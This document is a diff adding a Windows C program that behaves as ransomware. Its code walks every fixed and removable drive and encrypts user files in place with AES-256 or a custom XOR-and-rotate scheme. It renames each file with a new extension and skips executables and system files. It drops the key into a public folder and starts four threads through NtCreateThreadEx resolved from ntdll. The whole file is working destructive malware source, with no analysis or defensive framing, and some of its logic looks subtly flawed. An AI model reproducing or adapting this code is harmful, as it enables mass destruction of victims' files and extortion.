@@ -1,0 +1,171 @@
+#include <windows.h>
+#include <wincrypt.h>
+#include <stdio.h>
+#pragma comment(lib, "advapi32.lib")
+#pragma comment(lib, "crypt32.lib")
+
+typedef NTSTATUS (NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS (NTAPI *fnNtClose)(HANDLE);
+typedef NTSTATUS (NTAPI *fnNtDelayExecution)(BOOLEAN, PLARGE_INTEGER);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+fnNtDelayExecution pNDE;
+
+BYTE sessionKey[32];
+BYTE iv[16];
+
+void GenerateRandomKey() {
+    HCRYPTPROV hProv;
+    CryptAcquireContext(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT);
+    CryptGenRandom(hProv, 32, sessionKey);
+    CryptGenRandom(hProv, 16, iv);
+    CryptReleaseContext(hProv, 0);
+}
+
+void XorEncryptFile(LPCSTR path) {
+    HANDLE hFile = CreateFileA(path, GENERIC_READ|GENERIC_WRITE, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return;
+    
+    DWORD size = GetFileSize(hFile, NULL);
+    if (size == 0 || size > 104857600) { CloseHandle(hFile); return; }
+    
+    BYTE* buf = (BYTE*)VirtualAlloc(NULL, size, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    if (!buf) { CloseHandle(hFile); return; }
+    
+    DWORD read;
+    ReadFile(hFile, buf, size, &read, NULL);
+    
+    for (DWORD i = 0; i < size; i++) {
+        buf[i] ^= sessionKey[i % 32];
+        buf[i] ^= iv[i % 16];
+        buf[i] = ~buf[i];
+        buf[i] = ((buf[i] << 3) | (buf[i] >> 5)) ^ sessionKey[(i + 7) % 32];
+    }
+    
+    SetFilePointer(hFile, 0, NULL, FILE_BEGIN);
+    DWORD written;
+    WriteFile(hFile, buf, size, &written, NULL);
+    
+    VirtualFree(buf, 0, MEM_RELEASE);
+    CloseHandle(hFile);
+    
+    char newPath[MAX_PATH];
+    char ext[16];
+    snprintf(ext, 16, ".%02X%02X%02X%02X", sessionKey[0], sessionKey[1], sessionKey[2], sessionKey[3]);
+    strcpy(newPath, path);
+    strcat(newPath, ext);
+    MoveFileA(path, newPath);
+}
+
+void AesEncryptFile(LPCSTR path) {
+    HANDLE hFile = CreateFileA(path, GENERIC_READ|GENERIC_WRITE, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return;
+    
+    DWORD size = GetFileSize(hFile, NULL);
+    if (size == 0 || size > 104857600) { CloseHandle(hFile); return; }
+    
+    BYTE* buf = (BYTE*)VirtualAlloc(NULL, size + 64, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    if (!buf) { CloseHandle(hFile); return; }
+    
+    DWORD read;
+    ReadFile(hFile, buf, size, &read, NULL);
+    
+    HCRYPTPROV hProv;
+    HCRYPTHASH hHash;
+    HCRYPTKEY hKey;
+    CryptAcquireContext(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT);
+    CryptCreateHash(hProv, CALG_SHA_256, 0, 0, &hHash);
+    CryptHashData(hHash, sessionKey, 32, 0);
+    CryptDeriveKey(hProv, CALG_AES_256, hHash, 0, &hKey);
+    CryptSetKeyParam(hKey, KP_IV, iv, 0);
+    
+    DWORD encLen = size;
+    CryptEncrypt(hKey, 0, TRUE, 0, buf, &encLen, size + 64);
+    
+    SetFilePointer(hFile, 0, NULL, FILE_BEGIN);
+    DWORD written;
+    WriteFile(hFile, buf, encLen, &written, NULL);
+    
+    CryptReleaseContext(hProv, 0);
+    CryptDestroyKey(hKey);
+    CryptDestroyHash(hHash);
+    VirtualFree(buf, 0, MEM_RELEASE);
+    CloseHandle(hFile);
+    
+    char newPath[MAX_PATH];
+    strcpy(newPath, path);
+    strcat(newPath, ".rnd");
+    MoveFileA(path, newPath);
+}
+
+void EncryptDirectoryRecursive(LPCSTR dir) {
+    char search[MAX_PATH];
+    WIN32_FIND_DATAA fd;
+    snprintf(search, MAX_PATH, "%s\\*", dir);
+    HANDLE hFind = FindFirstFileA(search, &fd);
+    if (hFind == INVALID_HANDLE_VALUE) return;
+    
+    do {
+        if (!strcmp(fd.cFileName, ".") || !strcmp(fd.cFileName, "..")) continue;
+        char full[MAX_PATH];
+        snprintf(full, MAX_PATH, "%s\\%s", dir, fd.cFileName);
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+            EncryptDirectoryRecursive(full);
+        } else {
+            const char* ext = strrchr(fd.cFileName, '.');
+            if (ext) {
+                const char* skip[] = {".exe",".dll",".sys",".rnd",".ini",".log",".dat"};
+                int skipit = 0;
+                for (int i = 0; i < 7; i++) if (!_stricmp(ext, skip[i])) { skipit = 1; break; }
+                if (!skipit) {
+                    if (rand() % 2) AesEncryptFile(full);
+                    else XorEncryptFile(full);
+                }
+            }
+        }
+    } while(FindNextFileA(hFind, &fd));
+    FindClose(hFind);
+}
+
+DWORD WINAPI EncryptAllThread(LPVOID lpParam) {
+    GenerateRandomKey();
+    
+    char drives[256];
+    GetLogicalDriveStringsA(255, drives);
+    char* drive = drives;
+    while(*drive) {
+        UINT type = GetDriveTypeA(drive);
+        if (type == DRIVE_FIXED || type == DRIVE_REMOVABLE) {
+            EncryptDirectoryRecursive(drive);
+        }
+        drive += strlen(drive)+1;
+    }
+    
+    char keyFile[MAX_PATH];
+    snprintf(keyFile, MAX_PATH, "C:\\Users\\Public\\key_%08X.bin", GetTickCount());
+    FILE* f = fopen(keyFile, "wb");
+    if (f) {
+        fwrite(sessionKey, 1, 32, f);
+        fwrite(iv, 1, 16, f);
+        fclose(f);
+    }
+    
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    pNDE = (fnNtDelayExecution)GetProcAddress(ntdll, "NtDelayExecution");
+    
+    HANDLE threads[4];
+    for (int i = 0; i < 4; i++) {
+        pNCTE(&threads[i], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), EncryptAllThread, NULL, 0, 0, 0, 0, NULL);
+    }
+    
+    for (int i = 0; i < 4; i++) pNC(threads[i]);
+    
+    return 0;
+}
